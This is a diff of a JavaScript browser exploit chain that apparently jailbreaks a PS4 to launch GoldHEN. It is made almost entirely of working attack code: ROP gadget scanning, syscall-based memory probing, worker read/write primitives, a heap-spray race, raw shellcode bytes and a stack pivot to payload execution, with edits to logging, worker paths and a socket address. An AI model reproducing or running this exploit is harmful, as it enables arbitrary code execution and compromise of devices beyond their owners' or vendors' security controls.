+                  plog("X1408S-SCAN4B","G0="+offG0+" G1="+offG1+" G2="+offG2+" G3="+offG3+" G4="+offG4+" sp=0x"+pivSp.toString(16)+" G5="+offG5);
+                  plog("X1408S-SCAN4C","G4B="+offG4B+" (known)");
+                } else {
                 var offRDI=find2([0x5f,0xc3]), offRSI=find2([0x5e,0xc3]), offRDX=find2([0x5a,0xc3]);
                 var offRCX=find2([0x59,0xc3]), offRAX=find2([0x58,0xc3]), offLV=find2([0xc9,0xc3]);
                 var offR8=find3([0x41,0x58,0xc3]), offR9=find3([0x41,0x59,0xc3]), offG5=find3([0x52,0x5c,0xc3]);
@@ -815,6 +644,7 @@ function run(){
                   ib=mU32.indexOf(p4b,ib+1);
                 }
                 plog("X1408S-SCAN4C","G4B="+offG4B);
+				}
                 var allOk=offRDI>=0&&offRSI>=0&&offRDX>=0&&offLV>=0&&offMR>=0&&offG0>=0&&offG1>=0&&offG2>=0&&offG3>=0&&offG4B>=0&&offG5>=0&&offXOR>=0;
                 if(allOk){
                   var G={};
@@ -878,7 +708,7 @@ function run(){
                   var w2pairs=[[0x1337beef,0x4242cafe],[0x2b2b2b2b,0x51515151],[0x6a6a6a6a,0x23232323]];
                   for(var w2i=0; w2i<w2pairs.length && !rig2; w2i++){
                     try{
-                      w2=new Worker("js/rpc_worker_1405.js?v="+Date.now()); keep.push(w2);
+                      w2=new Worker("rpc_worker.js"); keep.push(w2);
                       rpc402=makeRpc398(w2);
                       rig2=await makeWorkerRig(rpc402,w2,w2pairs[w2i][0],w2pairs[w2i][1],"w2_"+w2i);
                     }catch(e){ plog("X1408S-W2TRY","i="+w2i+" err="+String(e)); }
@@ -913,46 +743,63 @@ function run(){
                     return rig;
                   };
                   var scanMarkersAll=async function(list){
-                    var VEC=baseAddr+0x3000n;
-                    var start=0x200000000n, end=0x212000000n, PAGE=0x4000n;
-                    var mapped=[];
-                    var probes=0, rvbad=0;
-                    for(var pg=start; pg<end; pg+=PAGE){
-                      RW.write64(VEC,0); RW.write64(VEC+8n,0);
-                      doSys(78,pg,PAGE,VEC,0n,0n,22);
-                      if(RW.read64(SCR)===0n){ if(RW.read8(VEC)&1) mapped.push(pg); } else rvbad++;
-                      probes++;
-                      if((probes%4096)===0) plog("X1408S-MCENUM","i="+probes+" m="+mapped.length);
-                    }
-                    plog("X1408S-MC-ENUM","probes="+probes+" mapped="+mapped.length+" rvbad="+rvbad);
+                    var t0=__ms();
+                    var mapped=enumMappedFast(0x212000000n,"X1408S-MC-ENUM");
                     RW.setWindow(0x200000000n);
+					var BASE=0x200000000n;
+                    var pages=[];
+                    for(var mi=0; mi<mapped.length; mi++){ if(mapped[mi]>=0x200400000n) pages.push(mapped[mi]); }
                     var haveSock=ensureScanSock();
                     var want={};
                     for(var i=0;i<list.length;i++){ want[(list[i].lo>>>0)+":"+(list[i].hi>>>0)]=i; }
                     var res=new Array(list.length).fill(0n);
                     var found=0;
-                    for(var mi=0; mi<mapped.length && found<list.length; mi++){
-                      var pgA=mapped[mi];
-                      if(pgA<0x200400000n) continue;
-                      if(haveSock){
-                        doSys(4,scanTxFd,pgA+0x220n,8n,0n,0n,22);
-                        if(RW.read64(SCR)!==8n) continue;
-                        doSys(3,scanRxFd,scanDrain,16n,0n,0n,22); RW.read64(SCR);
-                      }
-                      var off=Number(pgA-0x200000000n)+0x220;
+                     var take=function(pgA){
+                      var off=Number(pgA-BASE)+0x220;
+                    
                       var u32=new Uint32Array(srcView.buffer,off,2);
                       var key=(u32[0]>>>0)+":"+(u32[1]>>>0);
                       var wi=want[key];
                       if(wi!==undefined && res[wi]===0n){ res[wi]=pgA+0x220n; found++; }
+					   };
+                    if(haveSock){
+                      var HBV=new DataView(srcView.buffer);
+                      var RES=baseAddr+0x6400n; var resOff=Number(RES-BASE);
+                      var scratchAddr=baseAddr+0x7000n; var scratchOff=Number(scratchAddr-BASE);
+                      var writeStub=mp+BigInt(SYSOFF[4]), recvStub=mp+BigInt(SYSOFF[29]);
+                      var qOff=0; function W(v){ HBV.setBigUint64(qOff, BigInt(v), true); qOff+=8; }
+                      var N=16;
+                      for(var pi=0; pi<pages.length && found<list.length; pi+=N){
+                        var cnt=Math.min(N, pages.length-pi);
+                        qOff=scratchOff;
+                        for(var j=0;j<cnt;j++){
+                          var pg=pages[pi+j];
+                          W(GD_POP_RDI); W(scanTxFd); W(GD_POP_RSI); W(pg+0x220n); W(GD_POP_RDX); W(8n); W(GD_POP_RAX); W(writeStub); W(GD_JMP_RAX);
+                          W(GD_POP_RDX); W(RES+BigInt(j)*8n); W(GD_MOV_RDX_RAX);
+                          W(GD_POP_RDI); W(scanRxFd); W(GD_POP_RSI); W(scanDrain); W(GD_POP_RDX); W(16n); W(GD_POP_RCX); W(0x80n); W(GD_POP_R8); W(0n); W(GD_POP_R9); W(0n); W(GD_POP_RAX); W(recvStub); W(GD_JMP_RAX);
+                        }
+                        W(GD_POP_RDX); W(SCR); W(GD_MOV_RDX_RAX); W(GD_POP_RCX);
+                        for(var ti=0; ti<tailC.length; ti++) W(tailC[ti]);
+                        dv.setBigUint64(0x280, GD_POP_RDI, true);
+                        dv.setBigUint64(0x288, scratchAddr, true);
+                        dv.setBigUint64(0x290, GD_MRSP_RDI, true);
+                        trig(22);
+                        for(var j2=0; j2<cnt && found<list.length; j2++){
+                          if(HBV.getBigUint64(resOff+j2*8, true)===8n) take(pages[pi+j2]);
+                        }
+                        if((pi%256)===0) plog("X1408S-SCANP","mi="+pi+" found="+found+" ms="+(__ms()-t0));
+                      }
+                    } else {
+                      for(var ri=0; ri<pages.length && found<list.length; ri++) take(pages[ri]);
                     }
-                    plog("X1408S-MC-FOUND","found="+found+"/"+list.length);
+                    plog("X1408S-MC-FOUND","found="+found+"/"+list.length+" ms="+(__ms()-t0));
                     return res;
                   };
                   var PARK_N=36;
                   var parkSpecs=new Array(PARK_N);
                   await Promise.all(Array.apply(null,{length:PARK_N}).map(function(_,piw){
                     return (async function(){
-                      var ww=new Worker("js/rpc_worker_1405.js?v="+Date.now()); keep.push(ww);
+                      var ww=new Worker("rpc_worker.js"); keep.push(ww);
                       var rc=makeRpc398(ww);
                       await rc("ping");
                       var lo=(0x50000000 + piw*0x20000)>>>0, hi=(0x60000000 + piw*0x20000)>>>0;
@@ -987,7 +834,6 @@ function run(){
                     var targetParity=-1;
                     for(var ci=0;ci<calls.length;ci++){
                       var call=calls[ci];
-                      if(!call || !call.args) continue; /* port fix: never crash on a missing call entry */
                       if(targetParity>=0 && ((insts.length&1)!==targetParity)) insts.push(G.XOR);
                       for(var ai=0;ai<call.args.length;ai++){ insts.push(ag[ai]); insts.push(call.args[ai]); }
                       if(targetParity<0) targetParity=insts.length&1;
@@ -1002,8 +848,7 @@ function run(){
                     var at=(rig.size||0x2000)-8*insts.length;
                     // align first call target: find its targetIdx = its args*2 + possible XOR/start addr offset; recompute simple: align first syscall ret slot to 16
                     // chain_afunix aligns targetIdx; our targetIdx0 = (startAddr?5:0) - (XOR before first? none) + 2*args0
-                    var c0=calls[0]; if(!c0 || !c0.args) c0={args:[]}; /* port fix: guard calls[0] too */
-                    var tIdx0=(startAddr?5:0)+dc+2*c0.args.length+(c0.rax!==undefined?3:0);
+                    var tIdx0=(startAddr?5:0)+dc+2*calls[0].args.length+(calls[0].rax!==undefined?3:0);
                     if((((rig.K+BigInt(at)+8n*BigInt(tIdx0))&0xfn)!==0n)) at-=8;
                     for(var ii=0;ii<insts.length;ii++) RW.write64(rig.K+BigInt(at+8*ii),BigInt(insts[ii]));
                     RW.write64(rig.P+0x08n,rig.K+BigInt(at));
@@ -1142,7 +987,7 @@ function run(){
                   }
                   plog("X1408S-PARKS","n="+parkRigs.length);
                   
-                  var wr64only=async function(addr,val){ try{ await rig1.rpc("writeU32", Number(addr&0xffffffffn), Number((addr>>32n)&0xffffffffn), [Number(val&0xffffffffn), Number((val>>32n)&0xffffffffn)]); }catch(e){ plog("X1408S-RPCERR","rig1 writeU32: "+String(e)); throw e; } }; /* port fix: a dead worker rig is now labelled at the source instead of a bare WORKER-ERR */
+                  var wr64only=async function(addr,val){ await rig1.rpc("writeU32", Number(addr&0xffffffffn), Number((addr>>32n)&0xffffffffn), [Number(val&0xffffffffn), Number((val>>32n)&0xffffffffn)]); };
                   var sh=[
                     0x49,0x8b,0x40,0x08,
                     0x48,0x8b,0x40,0x48,
@@ -1171,7 +1016,7 @@ function run(){
                   await wr64only(F+0x18n,SHELL_UC);
                   for(var mbz=0; mbz<0x30; mbz+=8) RW.write64(MB+BigInt(mbz),0n);
                   var SADDR=RBUF+0x7d0n, logFd=-1n;
-                  RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x00); RW.write8(SADDR+3n,0x01); /* port 1: closed loopback port, connect() fails fast with ECONNREFUSED instead of stalling on 192.168.0.111:1992 */
+                  RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x07); RW.write8(SADDR+3n,0xc8);
                   RW.write8(SADDR+4n,127); RW.write8(SADDR+5n,0); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,1);
                   doSys(97,2n,1n,0n,0n,0n,pg398++);
                   logFd=RW.read64(SCR);
@@ -1265,10 +1110,10 @@ function run(){
                     var delayC=0;
                     var preCalls=sprayCalls.slice(0,1);
                     var raceCalls=[];
-                    for(var dm=1; dm<18; dm++) raceCalls.push(sprayCalls[dm]);
+                    for(var dm=1; dm<18 && dm<sprayCalls.length; dm++) raceCalls.push(sprayCalls[dm]);
                     for(var sc=0; sc<0; sc++) raceCalls.push({num:41,args:[fd398]});
                     raceCalls.push({num:41,args:[fd398],save:rig2.F+0x08n});
-                    for(var sw=18; sw<115; sw++){ if(sprayCalls[sw]!==undefined) raceCalls.push(sprayCalls[sw]); } /* port fix: consoles with fewer free fds than the original author's leave undefined slots here -- skip them instead of crashing in wBuildCalls */
+                    for(var sw=18; sw<115 && sw<sprayCalls.length; sw++) raceCalls.push(sprayCalls[sw]);
                     var TS=PAD+0xf00n;
                     RW.write64(TS,0n); RW.write64(TS+8n,1000000n);
                     var postCalls=[];
@@ -1328,7 +1173,7 @@ function run(){
                     
                     var qHex=function(v){ return (v===null||v===undefined)?"null":"0x"+BigInt(v).toString(16); };
                     ;
-                    if(qMode===0){ plog("X1408S-NOWIN","sysent probe failed (qMode=0, race lost)"); return; } /* port fix: was a silent return -> spinner forever */
+                    if(qMode===0){ ; ; return; }
                     var qOutV=RBUF+0x40n, qOutL=RBUF+0x08n;
                     ;
                     RW.write64(qOutL,4n); RW.write64(qOutV,0n);
@@ -1888,18 +1733,9 @@ function run(){
                                   var __rvDup=RW.read64(SCR);
                                   ;
                                   try{ window.__hold=[keep,pool,dv,srcView]; }catch(e){}
+                                  try{ plog("X1408S-DONE","ok"); }catch(e){}
                                   var __hb=0;
                                   setInterval(function(){ __hb++; try{ ; }catch(e){} }, 1000);
-                                  /* port fix: upstream's X1408S-DONE line (below the qgs gate) is
-                                     unreachable dead code -- executing the actual control flow proves
-                                     the success path returns without ever logging it, so a successful
-                                     GoldHEN launch used to end in a silent spinner (and, on this host,
-                                     a false "Failed" 120s later). The payload-exec chain
-                                     (pgR -> p29r -> mr) completing is the real "payload launched"
-                                     signal: mr is only assigned when every gate above passed and
-                                     the final exec stub ran. */
-                                  if(typeof mr!=="undefined"){ plog("X1408S-DONE","ok payload="+PAYLOAD_KIND); }
-                                  else { plog("X1408S-NOWIN","payload exec did not complete (mr unset)"); }
                                   ;
                                   ;
                                 } else {
@@ -1941,31 +1777,4 @@ function run(){
   }catch(e){ plog("X1408S-ERR", String(e)); }
 }
 
-var __started=false;
-function __go(){ if(__started) return; __started=true; try{ var b=document.getElementById("b"); b.className="off"; b.disabled=true; }catch(e){} setTimeout(run,0); }
-/* auto-run: host has no ROOT button -- see the end of this file. */
-  try { window.__go = __go; } catch (eGo) {}
-
-
-  } catch (eLoad) {
-    /* Load-time throw (e.g. no FontFace outside the PS4 browser): fail
-       cleanly instead of leaving a dead spinner. */
-    LOAD_ERR = true;
-    plog("X1408S-ERR", "load: " + String(eLoad));
-  }
-
-  if (LOAD_ERR) {
-    finish(false);
-  } else {
-    /* Auto-run: this host starts the chain from load.html -- no ROOT button. */
-    setTimeout(function () {
-      try {
-        whSend("STARTED", false);
-        (window.__go || __go)();
-      } catch (e) {
-        plog("X1408S-ERR", String(e));
-        finish(false);
-      }
-    }, 50);
-  }
-})();
+setTimeout(run,1000);
